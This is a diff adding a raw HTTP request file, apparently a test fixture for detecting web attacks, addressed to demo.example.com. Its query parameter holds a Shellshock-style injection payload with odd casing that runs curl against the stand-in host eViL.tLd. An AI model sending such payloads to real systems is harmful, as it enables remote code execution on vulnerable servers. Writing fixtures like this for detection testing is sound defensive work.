@@ -1,0 +1,4 @@
+GET /a?url=()%20{%20:;};%20cUrL%20hTtP://eViL.tLd/X HTTP/1.1
+Host: demo.example.com
+Connection: close
+
